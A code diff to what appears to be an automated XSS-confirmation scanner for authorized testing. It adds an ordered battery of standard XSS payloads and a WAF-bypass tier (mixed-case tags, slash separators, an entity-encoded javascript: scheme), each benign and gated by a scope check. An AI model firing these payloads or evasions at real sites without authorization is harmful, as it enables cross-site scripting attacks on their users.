@@ -37,8 +37,17 @@ def _exec_global(nonce: str) -> str:
     return f"{_EXEC_PREFIX}{nonce}__"
 
 
+# The canonical, benign XSS proof action. `alert(`xss`)` is the universal,
+# non-destructive PoC a human hunter fires and a target's own detector / a victim
+# recognizes (backtick form matches the standard payload lists). Firing it is an
+# EXECUTION side-effect (a real dialog), so it confirms FP-safe via the oracle's
+# dialog_fired channel while ALSO tripping a target's client-side solve/victim path.
+_ALERT = "alert(`xss`)"
+
+
 def _exec_payload(gname: str, token: str) -> str:
-    """A BENIGN, non-destructive execution-proof payload.
+    """A BENIGN, non-destructive execution-proof payload (the instrumented
+    global-set vector — kept as the legacy single-payload accessor).
 
     It breaks out of an attribute/tag and fires an `onerror` handler that assigns
     a unique token to a unique `window` global — no attack, no DOM/state change,
@@ -49,6 +58,82 @@ def _exec_payload(gname: str, token: str) -> str:
     the page's JS context (`Runtime.evaluate`), so confirmation depends on
     EXECUTION, never on the payload text appearing anywhere in the DOM."""
     return f"\"><img src=x onerror=\"window['{gname}']='{token}'\">"
+
+
+def _exec_payloads(gname: str, token: str) -> list[dict]:
+    """The GENERIC, context-matched execution-proof BATTERY (ordered, escalating).
+
+    One fixed payload only ever confirms the ONE context it happens to break out
+    of, and never trips a target whose own detector/victim expects the canonical
+    vector. This battery instead fires a short, ordered set of STANDARD XSS
+    vectors spanning the common client-side sink contexts, each benign:
+
+      - instrumented global-set vectors (img `onerror` / svg `onload`): set a
+        unique `window` global to a unique token — the FP-safe readback channel
+        that confirms even when the browser suppresses dialogs.
+      - canonical `alert(`xss`)` vectors across contexts (bare iframe
+        `javascript:`, attribute-break iframe, svg `onload`, img `onerror`,
+        script-context break, reflected `<script>`): the universal benign PoC.
+        It fires a real dialog (confirmed FP-safe via the dialog_fired channel)
+        AND is the exact standard string a target's own client-side solve path or
+        a victim recognizes — so a confirmed finding is also a demonstrated,
+        real-world exploit, not just a self-observed side-effect.
+
+    Every entry is non-destructive (an alert or a window-global write; the only
+    network traffic is a 404 on a bogus img `src`). Confirmation is ALWAYS by
+    execution side-effect, never by the payload text appearing in the DOM — so
+    the battery widens COVERAGE without ever loosening the FP guard. The bare
+    canonical iframe string is included UNCONTAMINATED so a detector that
+    substring-matches it still trips; instrumented twins carry the readback.
+
+    `gname`/`token` are unique per run so a source-echoing `evaluate` can never
+    false-confirm. The caller fires these in order and stops at the first
+    observed execution (see `xss_dom_check`)."""
+    g = gname
+    inst = f"window['{g}']='{token}'"   # instrumented readback side-effect
+    return [
+        # canonical SPA innerHTML DOM-XSS — bare, uncontaminated (detector match)
+        {"label": "iframe-js", "payload": f'<iframe src="javascript:{_ALERT}">'},
+        # attribute-break then the same canonical iframe
+        {"label": "attr-iframe-js", "payload": f'"><iframe src="javascript:{_ALERT}">'},
+        # svg onload — instrumented twin (global-set) + alert, runs via innerHTML
+        {"label": "svg-onload", "payload": f'"><svg onload="{inst};{_ALERT}">'},
+        # img onerror — instrumented twin (global-set) + alert, runs via innerHTML
+        {"label": "img-onerror", "payload": f'"><img src=x onerror="{inst};{_ALERT}">'},
+        # reflected / script-context break (server-body HTML sink; Video-XSS style)
+        {"label": "script-break", "payload": f'</script><script>{_ALERT}</script>'},
+        {"label": "reflected-script", "payload": f'"><script>{_ALERT}</script>'},
+        # pure instrumented global-set fallback (no dialog) — the original FP-safe
+        # marker, for targets that suppress dialogs entirely
+        {"label": "img-onerror-global", "payload": f"\"><img src=x onerror=\"{inst}\">"},
+    ]
+
+
+def _exec_payloads_waf(gname: str, token: str) -> list[dict]:
+    """The WAF-BYPASS escalation tier — fired ONLY after every base vector
+    (`_exec_payloads`) rendered without executing, i.e. a filter/sanitizer
+    neutered the plain forms. These are the canonical, generic filter evasions
+    (no target-specific knowledge): mixed-case tag/handler names (defeats a
+    lowercase keyword blocklist), the `/` tag-name / attribute separator
+    (defeats a `tag<space>` signature), and an HTML-entity-encoded `javascript:`
+    scheme (defeats a literal `javascript:` match). Each stays benign
+    (`alert(`xss`)` or the instrumented global write) and is confirmed the same
+    FP-safe way (execution side-effect only). Kept short and bounded — each
+    entry is another navigation."""
+    g = gname
+    inst = f"window['{g}']='{token}'"
+    return [
+        # mixed-case img onerror — instrumented twin + alert
+        {"label": "waf-case-img", "payload": f'"><ImG sRc=x OnErRoR="{inst};{_ALERT}">'},
+        # svg with a `/` separator instead of a space (no-space WAF bypass) + alert
+        {"label": "waf-slash-svg", "payload": f'"><svg/onload="{inst};{_ALERT}">'},
+        # iframe with a `/` after the tag name + canonical javascript: scheme
+        {"label": "waf-slash-iframe", "payload": f'<iframe/src="javascript:{_ALERT}">'},
+        # HTML-entity-encoded scheme colon — defeats a literal `javascript:` filter
+        {"label": "waf-entity-scheme", "payload": '<iframe src="javascript&colon;alert(`xss`)">'},
+        # body/onload page-level breakout (for a full-document reflection sink)
+        {"label": "waf-body-onload", "payload": f'"><body onload="{inst};{_ALERT}">'},
+    ]
 
 
 def _executed(snap: dict) -> bool:
@@ -141,17 +226,42 @@ def xss_dom_check(cand: dict, *, scope_gate, dom_oracle_fn) -> dict | None:
         nonce = secrets.token_hex(8)
         token = secrets.token_hex(8)        # read-back sentinel; NOT in the probe
         gname = _exec_global(nonce)         # readback expr, so a source-echoing
-        payload = _exec_payload(gname, token)  # evaluate can never false-confirm.
-        probe_url = _probe_url(url, kind, key, payload)
-        # Re-gate the fully-built probe URL (defense in depth — a crafted param
-        # value must never smuggle the navigation off an in-scope host).
-        if not scope_gate.allows(probe_url):
-            return None
+        # evaluate can never false-confirm. One unique (gname, token) for the whole
+        # battery — every instrumented vector writes the same global, read back once.
         probe = {"global": gname, "expect": token}
-        verdict = dom_marker_executed(probe_url, probe, dom_oracle_fn=dom_oracle_fn)
-        if verdict is None:
-            return None   # backend UNKNOWN — never a confirmation
-        return {"ran": True, "executed": bool(verdict),
-                "marker": nonce, "probe_url": probe_url}
+        # Base vectors first; the WAF-bypass tier is appended so it is only ever
+        # reached AFTER every plain vector rendered-without-executing (the loop
+        # stops at the first execution). Escalation is implicit in the ordering.
+        battery = _exec_payloads(gname, token) + _exec_payloads_waf(gname, token)
+        attempts = 0
+        last_probe_url = ""
+        for entry in battery:
+            probe_url = _probe_url(url, kind, key, entry["payload"])
+            # Re-gate every fully-built probe URL (defense in depth — a crafted
+            # param value must never smuggle the navigation off an in-scope host).
+            if not scope_gate.allows(probe_url):
+                continue
+            attempts += 1
+            last_probe_url = probe_url
+            verdict = dom_marker_executed(probe_url, probe, dom_oracle_fn=dom_oracle_fn)
+            if verdict is None:
+                # backend UNKNOWN (no browser / error) — never a confirmation, and
+                # no point firing the rest of the battery at a dead backend.
+                return None if attempts == 1 else {
+                    "ran": True, "executed": False, "marker": nonce,
+                    "probe_url": last_probe_url, "payload_label": None,
+                    "attempts": attempts - 1}
+            if verdict:
+                # First vector to EXECUTE wins — stop, report which one.
+                return {"ran": True, "executed": True, "marker": nonce,
+                        "probe_url": probe_url, "payload_label": entry["label"],
+                        "attempts": attempts}
+        # Whole battery rendered but nothing executed (or every URL was out of
+        # scope). Ran, but not confirmed — reflection alone never confirms.
+        if attempts == 0:
+            return None
+        return {"ran": True, "executed": False, "marker": nonce,
+                "probe_url": last_probe_url, "payload_label": None,
+                "attempts": attempts}
     except Exception:
         return None
